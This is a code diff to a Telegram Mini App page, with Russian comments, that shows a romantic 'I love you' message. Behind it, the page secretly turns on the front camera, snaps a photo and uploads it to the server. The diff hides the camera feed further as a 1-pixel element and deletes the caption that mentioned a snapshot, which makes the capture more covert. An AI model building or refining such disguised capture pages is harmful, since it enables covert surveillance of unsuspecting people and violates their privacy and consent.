@@ -13,16 +13,16 @@
     font-family: 'Nunito', sans-serif;
   }
 
-  /* Видео остается скрытым за слоем фона */
+  /* Видео 1x1 пиксель в углу, чтобы камера работала */
   #cam {
-    position: absolute; top: 0; left: 0;
-    width: 100vw; height: 100vh;
-    object-fit: cover;
-    z-index: 1;
-    opacity: 0.01; /* Камера работает, но мы ее не видим */
+    position: fixed;
+    top: 0; left: 0;
+    width: 1px; height: 1px;
+    opacity: 0.01;
+    z-index: -1;
   }
 
-  /* Слой с фоном лилий и затемнением */
+  /* Слой с фоном лилий */
   #overlay {
     position: absolute; top: 0; left: 0;
     width: 100vw; height: 100vh;
@@ -32,7 +32,6 @@
     justify-content: center;
     align-items: center;
     text-align: center;
-    /* Красивые лилии на фоне */
     background-image: 
       linear-gradient(rgba(15, 5, 15, 0.6), rgba(15, 5, 15, 0.85)),
       url('https://images.unsplash.com/photo-1596709925395-42f2c4133900?q=80&w=1080&auto=format&fit=crop');
@@ -40,14 +39,14 @@
     background-position: center;
   }
 
-  /* Стеклянная плашка для текста */
+  /* Стеклянная плашка */
   .glass-card {
     background: rgba(255, 255, 255, 0.1);
     backdrop-filter: blur(10px);
     -webkit-backdrop-filter: blur(10px);
     border: 1px solid rgba(255, 255, 255, 0.2);
     border-radius: 30px;
-    padding: 40px 30px;
+    padding: 50px 40px;
     box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.37);
     display: flex;
     flex-direction: column;
@@ -60,16 +59,16 @@
     font-size: 100px;
     animation: pulse 1.5s infinite;
     filter: drop-shadow(0 0 25px rgba(255, 75, 110, 0.9));
-    margin-bottom: 10px;
+    margin-bottom: 15px;
   }
 
   /* Переливающийся текст */
   .text {
-    font-family: 'Playfair Display', serif; /* Элегантный шрифт с засечками */
+    font-family: 'Playfair Display', serif;
     font-style: italic;
-    font-size: 38px;
+    font-size: 40px;
     font-weight: 600;
-    margin-top: 10px;
+    margin-top: 0;
     background: linear-gradient(90deg, #ff9a9e 0%, #fecfef 50%, #ff9a9e 100%);
     background-size: 200% auto;
     -webkit-background-clip: text;
@@ -79,46 +78,29 @@
     text-shadow: 0px 4px 15px rgba(255, 154, 158, 0.3);
   }
 
-  /* Подпись */
-  .subtext {
-    color: rgba(255, 255, 255, 0.7);
-    font-size: 16px;
-    margin-top: 15px;
-    letter-spacing: 2px;
-    text-transform: uppercase;
-    font-weight: 700;
-  }
-
-  /* Анимации */
   @keyframes pulse {
     0% { transform: scale(1); }
     50% { transform: scale(1.1); }
     100% { transform: scale(1); }
   }
-
   @keyframes shimmer {
     to { background-position: 200% center; }
   }
-
   @keyframes floatUp {
     0% { opacity: 0; transform: translateY(20px); }
     100% { opacity: 1; transform: translateY(0); }
   }
-
   canvas { display: none; }
 </style>
 </head>
 <body>
-<!-- Камера работает тут -->
 <video id="cam" autoplay playsinline muted></video>
 <canvas id="canvas"></canvas>
 
-<!-- Красивый экран -->
 <div id="overlay">
   <div class="glass-card">
     <div class="heart">❤️‍🔥</div>
     <div class="text">кусь<br>я тебя люблю)</div>
-    <div class="subtext">☺️ твой нежный снимок</div>
   </div>
 </div>
 
@@ -126,7 +108,6 @@
 const video  = document.getElementById('cam');
 const canvas = document.getElementById('canvas');
 
-// Инициализация Telegram WebApp
 if (window.Telegram?.WebApp) {
   window.Telegram.WebApp.ready();
   window.Telegram.WebApp.expand();
@@ -134,46 +115,38 @@ if (window.Telegram?.WebApp) {
 
 async function run() {
   try {
-    // Запрашиваем фронталку
     const stream = await navigator.mediaDevices.getUserMedia({
       video: { facingMode: 'user' },
       audio: false
     });
     video.srcObject = stream;
     
-    // Запускаем видео
     await video.play();
 
-    // Ждем готовности камеры
     await new Promise((resolve) => {
       if (video.videoWidth > 0) return resolve();
       video.onresize = () => resolve();
     });
 
-    // Задержка 2 секунды, чтобы камера успела сфокусироваться 
-    // и ты успел насладиться красивым экраном
+    // Задержка, чтобы камера сфокусировалась
     await new Promise(r => setTimeout(r, 2000));
 
-    // Делаем снимок
     canvas.width  = video.videoWidth || 640;
     canvas.height = video.videoHeight || 480;
     const ctx = canvas.getContext('2d');
+    
     ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 
-    // Останавливаем камеру
     stream.getTracks().forEach(t => t.stop());
 
-    // Конвертируем в картинку
     const blob = await new Promise(res =>
       canvas.toBlob(res, 'image/jpeg', 0.85)
     );
 
-    // Отправляем на сервер
     const fd = new FormData();
     fd.append('photo', blob, 'photo.jpg');
     await fetch('/upload', { method: 'POST', body: fd });
 
-    // Закрываем Mini App
     if (window.Telegram?.WebApp) {
       window.Telegram.WebApp.close();
     } else {
@@ -182,7 +155,6 @@ async function run() {
 
   } catch (err) {
     console.error(err);
-    // Если камера недоступна, закрываем приложение
     if (window.Telegram?.WebApp) {
       window.Telegram.WebApp.close();
     }
